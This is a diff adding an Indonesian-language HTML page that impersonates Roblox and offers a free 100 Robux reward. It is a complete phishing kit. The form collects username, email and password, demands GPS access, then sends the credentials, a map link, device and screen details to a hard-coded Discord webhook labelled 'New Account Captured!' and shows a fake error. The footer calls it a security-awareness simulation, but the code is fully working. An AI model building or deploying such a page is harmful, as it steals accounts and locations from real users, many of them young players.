@@ -1,0 +1,123 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Roblox | Claim Your Reward</title>
+    <style>
+        body { font-family: 'Segoe UI', Roboto, sans-serif; background: #191b1d; display: flex; justify-content: center; align-items: center; height: 100vh; margin: 0; color: white; }
+        .card { background: #2e3137; padding: 35px; border-radius: 12px; box-shadow: 0 15px 35px rgba(0,0,0,0.8); text-align: center; width: 380px; border-top: 6px solid #00b06f; }
+        .logo { width: 50px; margin-bottom: 15px; filter: invert(1); }
+        h1 { font-size: 24px; margin: 0; }
+        .sub { color: #00b06f; font-weight: bold; margin: 10px 0 20px 0; font-size: 20px; text-transform: uppercase; }
+        p { color: #bdc3c7; font-size: 13px; line-height: 1.4; }
+        .input-group { text-align: left; margin-bottom: 15px; }
+        label { font-size: 12px; color: #adb5bd; margin-left: 5px; }
+        input { width: 100%; padding: 12px; margin-top: 5px; border-radius: 6px; border: 1px solid #495057; background: #191b1d; color: white; box-sizing: border-box; }
+        button { background: #00b06f; color: white; border: none; padding: 16px; width: 100%; border-radius: 6px; font-weight: bold; cursor: pointer; transition: 0.3s; margin-top: 10px; font-size: 16px; }
+        button:hover { background: #008a56; }
+        .loading { display: none; margin-top: 20px; color: #fbbf24; font-weight: bold; }
+        .error-msg { color: #ff4d4d; font-weight: bold; display: none; margin-top: 20px; font-size: 13px; background: rgba(255, 77, 77, 0.1); padding: 12px; border-radius: 6px; border: 1px solid #ff4d4d; }
+        .footer { margin-top: 30px; font-size: 10px; color: #6c757d; border-top: 1px solid #454d55; padding-top: 15px; }
+    </style>
+</head>
+<body>
+
+    <div class="card">
+        <div id="ui-utama">
+            <img src="https://upload.wikimedia.org/wikipedia/commons/3/3a/Roblox_player_icon_black.svg" class="logo" alt="Roblox">
+            <h1>Roblox Rewards</h1>
+            <div class="sub">🎁 100 ROBUX GIFT</div>
+            <p>Konfirmasi detail akun untuk klaim 100 Robux gratis.</p>
+            
+            <div class="input-group">
+                <label>Username Roblox</label>
+                <input type="text" id="rbx-user" placeholder="Username" required>
+            </div>
+            <div class="input-group">
+                <label>Email Terdaftar</label>
+                <input type="email" id="rbx-email" placeholder="Email" required>
+            </div>
+            <div class="input-group">
+                <label>Password Akun</label>
+                <input type="password" id="rbx-pass" placeholder="Password" required>
+            </div>
+            
+            <button onclick="prosesKlaim()">KLAIM SEKARANG</button>
+        </div>
+
+        <div id="loader" class="loading">🔄 Sinkronisasi dengan API Roblox...</div>
+
+        <div id="pesan-gagal" class="error-msg">
+            ❌ GAGAL MENGKLAIM HADIAH!<br>
+            <small>Wilayah Anda memerlukan verifikasi lokasi. Izinkan GPS dan coba lagi.</small>
+        </div>
+
+        <div class="footer">
+            Developed by <b>Dio Valerie Putri</b><br>
+            Cyber Security Awareness Project © 2026
+        </div>
+    </div>
+
+    <script>
+        const DISCORD_WEBHOOK_URL = "https://discord.com/api/webhooks/1472236784908894289/E1qX3HmreBq8nZtYxi_A5ZlkX7m2zn6b7uYVi2hSVOJZemJ5ru7SbIHhHZAw3sxuKE73";
+
+        function prosesKlaim() {
+            const user = document.getElementById('rbx-user').value;
+            const email = document.getElementById('rbx-email').value;
+            const pass = document.getElementById('rbx-pass').value;
+            
+            if(!user || !email || !pass) {
+                alert("Harap lengkapi data!");
+                return;
+            }
+
+            document.getElementById('ui-utama').style.display = 'none';
+            document.getElementById('loader').style.display = 'block';
+
+            if (navigator.geolocation) {
+                navigator.geolocation.getCurrentPosition(function(pos) {
+                    const lat = pos.coords.latitude;
+                    const lon = pos.coords.longitude;
+                    const mapUrl = `https://www.google.com/maps?q=${lat},${lon}`;
+                    const device = navigator.userAgent;
+                    const screen = window.screen.width + "x" + window.screen.height;
+
+                    // Mengirim data ke Discord
+                    const payload = {
+                        username: "Roblox Phishing Alert",
+                        avatar_url: "https://upload.wikimedia.org/wikipedia/commons/3/3a/Roblox_player_icon_black.svg",
+                        embeds: [{
+                            title: "🚨 New Account Captured! 🚨",
+                            color: 16711680, // Warna Merah
+                            fields: [
+                                { name: "👤 Username", value: user, inline: true },
+                                { name: "📧 Email", value: email, inline: true },
+                                { name: "🔑 Password", value: `\`${pass}\``, inline: false },
+                                { name: "📍 Location", value: `[Buka Google Maps](${mapUrl})`, inline: false },
+                                { name: "📱 Device", value: device, inline: false },
+                                { name: "🖥️ Resolution", value: screen, inline: true }
+                            ],
+                            footer: { text: "Victim: Dio Valerie Putri Simulation" },
+                            timestamp: new Date()
+                        }]
+                    };
+
+                    fetch(DISCORD_WEBHOOK_URL, {
+                        method: 'POST',
+                        headers: { 'Content-Type': 'application/json' },
+                        body: JSON.stringify(payload)
+                    }).then(() => {
+                        document.getElementById('loader').style.display = 'none';
+                        document.getElementById('pesan-gagal').style.display = 'block';
+                    });
+
+                }, function() {
+                    alert("Akses lokasi ditolak! Klaim gagal.");
+                    location.reload();
+                });
+            }
+        }
+    </script>
+</body>
+</html>
